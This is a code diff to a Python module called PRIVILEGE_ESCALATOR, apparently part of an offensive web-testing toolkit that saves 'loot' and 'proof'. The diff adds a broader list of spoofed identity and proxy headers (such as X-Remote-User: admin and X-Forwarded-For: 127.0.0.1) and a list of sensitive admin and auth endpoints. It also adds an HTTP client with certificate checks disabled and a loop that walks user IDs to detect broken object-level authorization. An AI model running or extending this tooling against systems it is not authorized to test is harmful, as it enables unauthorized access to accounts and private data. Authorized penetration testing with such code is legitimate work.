@@ -14,40 +14,101 @@ import json
 from pathlib import Path
 from typing import Any
 
-try:
-    from modules.transport import SecureTransport
-    from modules.loot_logger import save_session_loot
-    from modules.telemetry import stream_proof
-except ImportError:
-    SecureTransport = None
+import httpx
 
+try:
+    from modules.transport import SecureTransport as _ExternalSecureTransport
+except ImportError:
+    _ExternalSecureTransport = None
+
+try:
+    from modules.loot_logger import save_session_loot
+except ImportError:
     def save_session_loot(*args: Any, **kwargs: Any) -> None:
         return None
 
+try:
+    from modules.telemetry import stream_proof
+except ImportError:
     def stream_proof(*args: Any, **kwargs: Any) -> None:
         return None
 
+
 MODULE = "PRIVILEGE_ESCALATOR"
-VERSION = "5.1"
+VERSION = "5.2"
 
 PRIVILEGE_HEADERS: list[dict[str, str]] = [
     {"X-Role": "admin"},
     {"X-Admin": "true"},
     {"X-User-Id": "1"},
-    {"X-Original-URL": "/admin"},
     {"Role": "Administrator"},
+
+    # Identity metadata
+    {"X-Authenticated-User": "admin"},
+    {"X-Remote-User": "admin"},
+    {"X-Auth-User": "admin"},
+    {"X-Principal": "admin"},
+
+    # Proxy metadata
     {"X-Forwarded-For": "127.0.0.1"},
-    {"X-Custom-IP-Authorization": "127.0.0.1"},
+    {"X-Real-IP": "127.0.0.1"},
+
+    # Authorization metadata
+    {"X-Authenticated": "true"},
+    {"X-Access-Level": "admin"},
+    {"X-User-Role": "administrator"},
 ]
 
 DEFAULT_SENSITIVE_ENDPOINTS: list[str] = [
+    # Authentication
+    "/api/auth",
+    "/api/auth/login",
+    "/api/auth/logout",
+    "/api/auth/session",
+
+    # Administration
     "/api/admin",
-    "/api/users/1",
-    "/api/dashboard/stats",
-    "/api/settings",
+    "/api/admin/settings",
+
+    # User management
+    "/api/users",
     "/api/profile",
+
+    # Dashboard
+    "/api/dashboard",
+    "/api/dashboard/stats",
+
+    # Application settings
+    "/api/settings",
+
+    # Administrative interface
     "/admin",
 ]
+
+
+class _AsyncHttpFallbackTransport:
+    """Fallback async HTTP transport using httpx.AsyncClient when modules.transport is absent."""
+
+    def __init__(self, base_url: str, timeout: float = 10.0) -> None:
+        self.base_url = base_url.rstrip("/")
+        self._client = httpx.AsyncClient(
+            verify=False,
+            follow_redirects=True,
+            timeout=timeout,
+        )
+
+    async def get(self, path: str, headers: dict[str, str] | None = None) -> dict[str, Any]:
+        clean_path = path if str(path).startswith("/") else f"/{path}"
+        url = f"{self.base_url}{clean_path}"
+        resp = await self._client.get(url, headers=headers or {})
+        return {
+            "status_code": resp.status_code,
+            "headers": dict(resp.headers),
+            "text": resp.text,
+        }
+
+    async def close(self) -> None:
+        await self._client.aclose()
 
 
 def _evidence_dir() -> Path:
@@ -81,15 +142,44 @@ class PrivilegeEscalator:
         self.endpoints = list(self.shared_context.get("endpoints") or DEFAULT_SENSITIVE_ENDPOINTS)
         self.findings: list[dict[str, Any]] = []
         self.transport: Any = None
+        self.transport_mode: str = "fallback_httpx_async"
 
     async def __aenter__(self) -> "PrivilegeEscalator":
-        if SecureTransport is not None:
-            self.transport = SecureTransport(self.target_url)
+        if _ExternalSecureTransport is not None:
+            self.transport = _ExternalSecureTransport(self.target_url)
+            self.transport_mode = "modules.transport.SecureTransport"
+        else:
+            self.transport = _AsyncHttpFallbackTransport(self.target_url)
+            self.transport_mode = "fallback_httpx_async"
         return self
 
     async def __aexit__(self, exc_type: Any, exc: Any, tb: Any) -> None:
-        if self.transport and hasattr(self.transport, "close"):
-            await _maybe_await(self.transport.close())
+        if self.transport:
+            close_fn = getattr(self.transport, "close", None) or getattr(self.transport, "aclose", None)
+            if callable(close_fn):
+                try:
+                    await _maybe_await(close_fn())
+                except Exception:
+                    pass
+
+    async def _http_get(self, path: str, headers: dict[str, str] | None = None) -> tuple[int, str]:
+        if not self.transport:
+            return 0, ""
+
+        if hasattr(self.transport, "get") and callable(self.transport.get):
+            res = await _maybe_await(self.transport.get(path, headers=headers or {}))
+            if isinstance(res, dict):
+                return int(res.get("status_code", 0) or 0), str(res.get("text") or "")
+            return int(getattr(res, "status_code", 0) or 0), str(getattr(res, "text", "") or "")
+
+        if hasattr(self.transport, "request") and callable(self.transport.request):
+            raw_res = await _maybe_await(self.transport.request("GET", path))
+            if isinstance(raw_res, tuple) and len(raw_res) >= 3:
+                return int(raw_res[0] or 0), str(raw_res[2] or "")
+            if isinstance(raw_res, dict):
+                return int(raw_res.get("status_code", 0) or 0), str(raw_res.get("text") or "")
+
+        return 0, ""
 
     async def record_finding(
         self,
@@ -147,27 +237,26 @@ class PrivilegeEscalator:
 
         base_headers = self._get_injected_headers()
         try:
-            base_res = await self.transport.get(endpoint, headers=base_headers)
+            base_status, _ = await self._http_get(endpoint, headers=base_headers)
             for priv_header in PRIVILEGE_HEADERS:
                 test_headers = dict(base_headers)
                 test_headers.update(priv_header)
 
-                res = await self.transport.get(endpoint, headers=test_headers)
-                body = str(getattr(res, "text", "") or "")
+                status_code, body = await self._http_get(endpoint, headers=test_headers)
                 is_spa_shell = (
                     '<div id="root"></div>' in body
                     or '<div id="__next"></div>' in body
                     or "<html" in body.lower()
                 )
-                if res.status_code == 200 and not is_spa_shell and len(body) > 40:
-                    if getattr(base_res, "status_code", None) in (401, 403, 404):
+                if status_code == 200 and not is_spa_shell and len(body) > 40:
+                    if base_status in (401, 403, 404):
                         await self.record_finding(
                             "Privilege Escalation via Header Spoofing",
                             "CRITICAL",
                             endpoint,
                             {
                                 "injected_headers": test_headers,
-                                "status": res.status_code,
+                                "status": status_code,
                                 "sample": body[:300],
                             },
                         )
@@ -186,16 +275,15 @@ class PrivilegeEscalator:
             for uid in range(1, 15):
                 endpoint = f"{pattern}{uid}"
                 try:
-                    res = await self.transport.get(endpoint, headers=base_headers)
-                    body = str(getattr(res, "text", "") or "")
-                    if res.status_code == 200 and len(body) > 20 and "error" not in body.lower():
+                    status_code, body = await self._http_get(endpoint, headers=base_headers)
+                    if status_code == 200 and len(body) > 20 and "error" not in body.lower():
                         await self.record_finding(
                             "Broken Object Level Authorization (BOLA / IDOR)",
                             "HIGH",
                             endpoint,
                             {
                                 "resource_id": uid,
-                                "status": res.status_code,
+                                "status": status_code,
                                 "sample": body[:200],
                             },
                         )
@@ -203,16 +291,6 @@ class PrivilegeEscalator:
                     continue
 
     async def run_async(self) -> dict[str, Any]:
-        if SecureTransport is None:
-            return {
-                "status": "error",
-                "module": MODULE,
-                "version": VERSION,
-                "target": self.target_url,
-                "error": "SecureTransport module unavailable.",
-                "findings": [],
-            }
-
         async with self:
             for endpoint in self.endpoints:
                 await self.test_header_spoofing(endpoint)
@@ -220,15 +298,24 @@ class PrivilegeEscalator:
 
         report_path = _evidence_dir() / f"privesc_audit_{int(datetime.now(timezone.utc).timestamp())}.json"
         report_path.write_text(
-            json.dumps({"module": MODULE, "findings": self.findings}, indent=4),
+            json.dumps(
+                {
+                    "module": MODULE,
+                    "transport_mode": self.transport_mode,
+                    "findings": self.findings,
+                },
+                indent=4,
+            ),
             encoding="utf-8",
         )
         return {
             "status": "completed",
             "module": MODULE,
             "version": VERSION,
+            "transport_mode": self.transport_mode,
             "target": self.target_url,
             "report_path": str(report_path),
+            "findings_count": len(self.findings),
             "findings": self.findings,
         }
 
